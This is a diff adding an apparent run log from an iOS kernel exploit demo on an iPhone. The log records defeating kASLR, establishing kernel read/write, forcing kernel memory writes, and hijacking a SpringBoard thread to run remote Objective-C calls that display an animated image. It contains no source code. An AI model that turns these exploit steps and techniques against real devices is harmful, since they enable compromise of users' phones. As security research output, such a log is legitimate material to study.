@@ -1,0 +1,333 @@
+UI phase=0 (EXPLOIT)
+UI --auto-run requested
+UI EXPLOIT button pressed
+UI phase=1 (defeating kASLR...)
+===== Demo run begin 2026-12-26 05:18:26 +0000 machine=iPhone18,1 build=24A446 target=3 =====
+UI phase=1 (defeating kASLR...)
+SESSION_START id=157B42A7-BB42-4AF8-AAD7-9CB2077638F1
+TARGET iphone18,1-24A446-kaslr
+HWX_LAYOUT generic_read promoted=0x4798,0x48cc common=0x5608,0x573c symbol=80 common_index=17 capacity=32 source_run=7
+HWX_LAYOUT zero maps=0x4338/0x446c,0x545c/0x5590
+templates verified (read/write_max/write_exact/zero64) hwx_subtype=10
+KASLR CACHE HIT slide=0x0000000048f6c000 base=0xfffffe004ff78000
+UI phase=2 (running exploit...)
+KRW POINTERS static=0xfffffe000700c000 slide=0x0000000048f6c000 base=0xfffffe004ff78000 top=0xfffffe0054930000 trace_ring=0xfffffe00548ecee0 scratch=0xfffffe0054901ee0
+EXACT_SCRATCH SKIP route=h18_zero_max transient_target_zero=1
+KASLR PASS slide=0x0000000048f6c000 base=0xfffffe004ff78000 scratch=0xfffffe0054901ee0 qos=21 exact_store=ready fixed_copyout_relay=ready
+KRW_API INIT ready slide=0x0000000048f6c000 base=0xfffffe004ff78000 capabilities=0xbff elapsed_ms=103
+krw_init returned status=0 error=
+krw ready slide=0x48f6c000 base=0xfffffe004ff78000
+RemoteCall path=duo-worker
+Duo path: prepare worker token
+KRW_API INIT ready slide=0x0000000048f6c000 base=0xfffffe004ff78000 capabilities=0xbff elapsed_ms=0
+Duo worker connect=1 fd=5 error=none
+Duo worker attach=1 error=none
+RC DUO BEGIN slide=0x0000000048f6c000
+UI phase=3 (finding SpringBoard...)
+write64_max begin target=0xfffffe0054680150 value=0xffffffffffffffff
+write64_max issued target=0xfffffe0054680150 value=0xffffffffffffffff transport=loaded elapsed_ms=53
+write64_max begin target=0xfffffe0054680158 value=0x0000000000000100
+write64_max issued target=0xfffffe0054680158 value=0x0000000000000100 transport=loaded elapsed_ms=26
+write64_max begin target=0xfffffe00549044b0 value=0xfffffe0054904500
+write64_max issued target=0xfffffe00549044b0 value=0xfffffe0054904500 transport=loaded elapsed_ms=21
+write64_max begin target=0xfffffe00549044b8 value=0xfffffe0054904500
+write64_max issued target=0xfffffe00549044b8 value=0xfffffe0054904500 transport=loaded elapsed_ms=22
+write64_max begin target=0xfffffe00549044c0 value=0xfffffe0054904500
+write64_max issued target=0xfffffe00549044c0 value=0xfffffe0054904500 transport=loaded elapsed_ms=1538
+write64_max begin target=0xfffffe00549044e0 value=0xfffffe0054904500
+write64_max issued target=0xfffffe00549044e0 value=0xfffffe0054904500 transport=loaded elapsed_ms=34
+write64_max begin target=0xfffffe00549044e8 value=0xfffffe0054904508
+write64_max issued target=0xfffffe00549044e8 value=0xfffffe0054904508 transport=loaded elapsed_ms=24
+write64_max begin target=0xfffffe00549044f0 value=0xfffffe0054904508
+write64_max issued target=0xfffffe00549044f0 value=0xfffffe0054904508 transport=loaded elapsed_ms=21
+write64_max begin target=0xfffffe0054904500 value=0xfffffe0054904520
+write64_max issued target=0xfffffe0054904500 value=0xfffffe0054904520 transport=loaded elapsed_ms=1530
+write64_max begin target=0xfffffe0054904550 value=0x00000000000a0000
+write64_max issued target=0xfffffe0054904550 value=0x00000000000a0000 transport=loaded elapsed_ms=35
+H18_ZERO_REDIRECT READY procedure=0xfffffe00549043e0 vector=0xfffffe0054904500 descriptor=0xfffffe0054904520
+zero64 begin target=0xfffffe0054680168
+zero64 issued target=0xfffffe0054680168 transport=post-store-reject elapsed_ms=24
+write64_max begin target=0xfffffe0054680168 value=0xfffffe0054680230
+write64_max issued target=0xfffffe0054680168 value=0xfffffe0054680230 transport=loaded elapsed_ms=23
+bootstrap_write64 composed disposable=0xfffffe0054680168 value=0xfffffe0054680230
+write64_exact settle_ms=1200 route=h18_zero_max
+write64_exact PASS target=0xfffffe0054680168 value=0xfffffe0054680230 route=h18_zero_max transient_target_zero=1 total_ms=4553
+KBULK ACK_READY control=0xfffffe0054680150 data=0xfffffe00547811d0 observes=0xfffffe0054680230 flavor=5 count=12
+write64_max begin target=0xfffffe0054680218 value=0xffffffffffffffff
+write64_max issued target=0xfffffe0054680218 value=0xffffffffffffffff transport=loaded elapsed_ms=31
+write64_max begin target=0xfffffe0054680220 value=0x0000000000000100
+write64_max issued target=0xfffffe0054680220 value=0x0000000000000100 transport=loaded elapsed_ms=243
+KBULK BEGIN control=0xfffffe0054680218 data=0xfffffe00547812cc flavor=3 count=4 window=0x10 ack=1
+KRW_API bulk_session_begin PASS elapsed_ms=4940
+RC DUO TARGET pid=37 proc=0xf8fffe2eb55131c0 task=0xf8fffe2eb5513928 thread=0xf3fffe24205888e0 tro=0xfffffe1785fc6400 ctid=0xea643 list=head-oldest
+RC DUO DUMMY candidate=1/1 tro=0xfffffe1785ed1480 target=0xfffffe1785fc6400 ordering=exact-no-order
+RC DUO PAC prepared thread=0xfdfffe24205d18a0 cooperative=1 self_slide=0x0d354000 target_slide=0x0d354000 target_getpid=0x000000024525215c
+RC DUO STATE_MODE no_ptrauth=1 already=0 machine_word=0x0000000000000003 persistent=target-lifetime
+RC DUO GUARD address=0xf8fffe2eb5513f38 original=0x0000009900000000 deliver=0x0000001900000000
+RC DUO INJECT fields_ready=1 info=0x0000000000000017 code=0x200001000000f503
+RC DUO IO phase=transport-quiesce state=begin label=pre-tro timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=pre-tro
+RC DUO ARM HELPER prepared=0xf4fffe242141c100 dummy=0xfbfffe24212bd0c0
+RC DUO ARM owner=dedicated-wake-thread thread=0xf4fffe24221ee860 ctid=0xea53c rpc_thread_separated=1
+RC DUO IO phase=owner-store state=begin address=0xfbfffe24212bd508 owner=0xea53c
+RC DUO IO phase=owner-store state=done mode=queued-worker
+RC DUO ARM method=queued-worker-tro script_pass=1 flags=0x1f sp=0xfffffe868532b8c0 slot=0xfffffe868532b9e8 mask=0x000000000000104e port=0xb333
+RC DUO IO phase=mutex-wake state=begin owner=dedicated-thread
+RC DUO IO phase=mutex-wake state=done result=0x0 released=1
+RC DUO ARM COMPLETE helper_result=0x0 mode=queued-worker wait_ms=0 post_wake_triggered=1
+RC DUO INJECT ast=0x1000 code=0x200001000000f503 state=issued
+RC DUO TRAP exception=12 pc=0x000000024524ccd4 lr=0x0000000245250308 sp=0x000000016fa39dc0 flags=0x1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-dispatch timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-dispatch
+RC DUO STATE_REPLY phase=dispatch policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO DISPATCH mode=no-ptrauth pc=0x000000024525215c lr=0x0000000000000401 post_trap_krw=options-clear
+RC DUO RETURN exception=1 code0=0x0000000000000101 code1=0x0000000000000401 pc=0x0000000000000401 x0=0x0000000000000025 valid=1
+UI phase=4 (remotecalling... (1/3))
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-malloc timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-malloc
+RC DUO STATE_REPLY phase=malloc policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=malloc mode=no-ptrauth function=0x000000018d8a4c18 return=0x0600007442baa800 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-memset timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-memset
+RC DUO STATE_REPLY phase=memset policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=memset mode=no-ptrauth function=0x00000001996cb940 return=0x0600007442baa800 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-setjmp-spill timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-setjmp-spill
+RC DUO STATE_REPLY phase=setjmp-spill policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=setjmp-spill mode=no-ptrauth function=0x00000001996cf304 return=0x0000000000000000 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-setjmp-spill timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-setjmp-spill
+RC DUO STATE_REPLY phase=setjmp-spill policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=setjmp-spill mode=no-ptrauth function=0x00000001996cf304 return=0x0000000000000000 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:sharedApplication timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:sharedApplication
+RC DUO STATE_REPLY phase=objc:sharedApplication policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:sharedApplication mode=no-ptrauth function=0x0000000195354800 return=0x0800007450de8000 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:windows timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:windows
+RC DUO STATE_REPLY phase=objc:windows policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:windows mode=no-ptrauth function=0x0000000195354800 return=0x0300007452989830 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:firstObject timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:firstObject
+RC DUO STATE_REPLY phase=objc:firstObject policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:firstObject mode=no-ptrauth function=0x0000000195354800 return=0x07000074424d2c00 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:windowScene timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:windowScene
+RC DUO STATE_REPLY phase=objc:windowScene policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:windowScene mode=no-ptrauth function=0x0000000195354800 return=0x0c00007450030a00 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:alloc timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:alloc
+RC DUO STATE_REPLY phase=objc:alloc policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:alloc mode=no-ptrauth function=0x0000000195354800 return=0x0100007442741400 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:initWithWindowScene: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:initWithWindowScene:
+RC DUO STATE_REPLY phase=objc:initWithWindowScene: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:initWithWindowScene: mode=no-ptrauth function=0x0000000195354800 return=0x0100007442741400 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-window-level timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-window-level
+RC DUO STATE_REPLY phase=window-level policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=window-level mode=no-ptrauth function=0x000000019527f978 return=0x00000000000f4240 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setWindowLevel: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setWindowLevel:
+RC DUO STATE_REPLY phase=objc:setWindowLevel: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setWindowLevel: mode=no-ptrauth function=0x0000000195354800 return=0x0000000000000000 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setUserInteractionEnabled: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setUserInteractionEnabled:
+RC DUO STATE_REPLY phase=objc:setUserInteractionEnabled: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setUserInteractionEnabled: mode=no-ptrauth function=0x0000000195354800 return=0x0000000000000000 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-phase-1-duration timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-phase-1-duration
+RC DUO STATE_REPLY phase=phase-1-duration policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=phase-1-duration mode=no-ptrauth function=0x000000019527f978 return=0x000000000000000c exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-phase-1-run-loop timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-phase-1-run-loop
+RC DUO STATE_REPLY phase=phase-1-run-loop policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=phase-1-run-loop mode=no-ptrauth function=0x000000018d98a624 return=0x0000000000000003 exception=1 code1=0x0000000000000401 valid=1
+RC DUO CALL phase=phase-1 resumed=1 method=remote-run-loop seconds=12 reason=3
+UI phase=7 (remotecalling... (2/3))
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:stringWithUTF8String: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:stringWithUTF8String:
+RC DUO STATE_REPLY phase=objc:stringWithUTF8String: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:stringWithUTF8String: mode=no-ptrauth function=0x0000000195354800 return=0x0800007444dc8200 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:imageWithContentsOfFile: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:imageWithContentsOfFile:
+RC DUO STATE_REPLY phase=objc:imageWithContentsOfFile: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:imageWithContentsOfFile: mode=no-ptrauth function=0x0000000195354800 return=0x020000744348a080 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:CGImage timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:CGImage
+RC DUO STATE_REPLY phase=objc:CGImage policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:CGImage mode=no-ptrauth function=0x0000000195354800 return=0x0900007454155a40 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-image-scale timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-image-scale
+RC DUO STATE_REPLY phase=image-scale policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=image-scale mode=no-ptrauth function=0x000000019527f978 return=0x0000000000000002 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:imageWithCGImage:scale:orientation: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:imageWithCGImage:scale:orientation:
+RC DUO STATE_REPLY phase=objc:imageWithCGImage:scale:orientation: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:imageWithCGImage:scale:orientation: mode=no-ptrauth function=0x0000000195354800 return=0x0700007443489360 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:alloc timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:alloc
+RC DUO STATE_REPLY phase=objc:alloc policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:alloc mode=no-ptrauth function=0x0000000195354800 return=0x060000744224cf00 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:initWithImage: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:initWithImage:
+RC DUO STATE_REPLY phase=objc:initWithImage: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:initWithImage: mode=no-ptrauth function=0x0000000195354800 return=0x060000744224cf00 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:addSubview: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:addSubview:
+RC DUO STATE_REPLY phase=objc:addSubview: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:addSubview: mode=no-ptrauth function=0x0000000195354800 return=0x0000000000000000 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:layer timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:layer
+RC DUO STATE_REPLY phase=objc:layer policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:layer mode=no-ptrauth function=0x0000000195354800 return=0x0d0000745298a070 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:stringWithUTF8String: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:stringWithUTF8String:
+RC DUO STATE_REPLY phase=objc:stringWithUTF8String: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:stringWithUTF8String: mode=no-ptrauth function=0x0000000195354800 return=0xa04f3539d80b4af8 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:stringWithUTF8String: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:stringWithUTF8String:
+RC DUO STATE_REPLY phase=objc:stringWithUTF8String: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:stringWithUTF8String: mode=no-ptrauth function=0x0000000195354800 return=0x080000745419d180 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:animationWithKeyPath: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:animationWithKeyPath:
+RC DUO STATE_REPLY phase=objc:animationWithKeyPath: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:animationWithKeyPath: mode=no-ptrauth function=0x0000000195354800 return=0x0100007451ec1ba0 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:numberWithInt: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:numberWithInt:
+RC DUO STATE_REPLY phase=objc:numberWithInt: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:numberWithInt: mode=no-ptrauth function=0x0000000195354800 return=0xa0de851dd0dd2f3b exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setFromValue: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setFromValue:
+RC DUO STATE_REPLY phase=objc:setFromValue: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setFromValue: mode=no-ptrauth function=0x0000000195354800 return=0x0000000000000000 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:numberWithInt: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:numberWithInt:
+RC DUO STATE_REPLY phase=objc:numberWithInt: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:numberWithInt: mode=no-ptrauth function=0x0000000195354800 return=0xa0de851dd0dd94bb exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-phase-2-duration timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-phase-2-duration
+RC DUO STATE_REPLY phase=phase-2-duration policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=phase-2-duration mode=no-ptrauth function=0x000000019527f978 return=0x000000000000000c exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-phase-2-run-loop timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-phase-2-run-loop
+RC DUO STATE_REPLY phase=phase-2-run-loop policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=phase-2-run-loop mode=no-ptrauth function=0x000000018d98a624 return=0x0000000000000003 exception=1 code1=0x0000000000000401 valid=1
+RC DUO CALL phase=phase-2 resumed=1 method=remote-run-loop seconds=12 reason=3
+UI phase=8 (remotecalling... (3/3))
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setToValue: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setToValue:
+RC DUO STATE_REPLY phase=objc:setToValue: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setToValue: mode=no-ptrauth function=0x0000000195354800 return=0x0000000000000000 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-duration-x timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-duration-x
+RC DUO STATE_REPLY phase=duration-x policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=duration-x mode=no-ptrauth function=0x000000019526f378 return=0x0000000000000001 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setDuration: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setDuration:
+RC DUO STATE_REPLY phase=objc:setDuration: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setDuration: mode=no-ptrauth function=0x0000000195354800 return=0x00000001f4373fc0 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-repeat-duration-x timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-repeat-duration-x
+RC DUO STATE_REPLY phase=repeat-duration-x policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=repeat-duration-x mode=no-ptrauth function=0x000000019527f978 return=0x000000003b9aca00 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setRepeatDuration: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setRepeatDuration:
+RC DUO STATE_REPLY phase=objc:setRepeatDuration: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setRepeatDuration: mode=no-ptrauth function=0x0000000195354800 return=0x00000001f4373fc0 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setAutoreverses: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setAutoreverses:
+RC DUO STATE_REPLY phase=objc:setAutoreverses: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setAutoreverses: mode=no-ptrauth function=0x0000000195354800 return=0x00000001f4373fc0 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:functionWithName: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:functionWithName:
+RC DUO STATE_REPLY phase=objc:functionWithName: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:functionWithName: mode=no-ptrauth function=0x0000000195354800 return=0x010000745184d9e0 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setTimingFunction: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setTimingFunction:
+RC DUO STATE_REPLY phase=objc:setTimingFunction: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setTimingFunction: mode=no-ptrauth function=0x0000000195354800 return=0x0000000000000000 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-phase-3-checkin-duration timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-phase-3-checkin-duration
+RC DUO STATE_REPLY phase=phase-3-checkin-duration policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=phase-3-checkin-duration mode=no-ptrauth function=0x000000019527f978 return=0x0000000000000001 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-phase-3-checkin-run-loop timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-phase-3-checkin-run-loop
+RC DUO STATE_REPLY phase=phase-3-checkin-run-loop policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=phase-3-checkin-run-loop mode=no-ptrauth function=0x000000018d98a624 return=0x0000000000000003 exception=1 code1=0x0000000000000401 valid=1
+RC DUO CALL phase=phase-3-checkin resumed=1 method=remote-run-loop seconds=1 reason=3
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:stringWithUTF8String: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:stringWithUTF8String:
+RC DUO STATE_REPLY phase=objc:stringWithUTF8String: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:stringWithUTF8String: mode=no-ptrauth function=0x0000000195354800 return=0xa0de851dd0dd0a20 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:animationWithKeyPath: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:animationWithKeyPath:
+RC DUO STATE_REPLY phase=objc:animationWithKeyPath: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:animationWithKeyPath: mode=no-ptrauth function=0x0000000195354800 return=0x02000074529eca80 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setFromValue: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setFromValue:
+RC DUO STATE_REPLY phase=objc:setFromValue: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setFromValue: mode=no-ptrauth function=0x0000000195354800 return=0x0000000000000000 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:numberWithInt: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:numberWithInt:
+RC DUO STATE_REPLY phase=objc:numberWithInt: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:numberWithInt: mode=no-ptrauth function=0x0000000195354800 return=0xa0de851dd0dc02bb exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setToValue: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setToValue:
+RC DUO STATE_REPLY phase=objc:setToValue: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setToValue: mode=no-ptrauth function=0x0000000195354800 return=0x0000000000000000 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-duration-y timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-duration-y
+RC DUO STATE_REPLY phase=duration-y policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=duration-y mode=no-ptrauth function=0x000000019526f378 return=0x0000000000000001 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setDuration: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setDuration:
+RC DUO STATE_REPLY phase=objc:setDuration: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setDuration: mode=no-ptrauth function=0x0000000195354800 return=0x00000001f4373fc0 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-repeat-duration-y timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-repeat-duration-y
+RC DUO STATE_REPLY phase=repeat-duration-y policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=repeat-duration-y mode=no-ptrauth function=0x000000019527f978 return=0x000000003b9aca00 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setRepeatDuration: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setRepeatDuration:
+RC DUO STATE_REPLY phase=objc:setRepeatDuration: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setRepeatDuration: mode=no-ptrauth function=0x0000000195354800 return=0x00000001f4373fc0 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setAutoreverses: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setAutoreverses:
+RC DUO STATE_REPLY phase=objc:setAutoreverses: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setAutoreverses: mode=no-ptrauth function=0x0000000195354800 return=0x00000001f4373fc0 exception=1 code1=0x0000000000000401 valid=1
+RC DUO IO phase=transport-quiesce state=begin label=state-reply-objc:setTimingFunction: timeout_ms=180000
+RC DUO IO phase=transport-quiesce state=done label=state-reply-objc:setTimingFunction:
+RC DUO STATE_REPLY phase=objc:setTimingFunction: policy=mach-exception-bit-clear options=0x0000000001000042
+RC DUO CALL call=objc:setTimingFunction: mode=no-ptrauth function=0x0000000195354800 return=0x0000000000000000 exception=1 code1=0x0000000000000401 valid=1
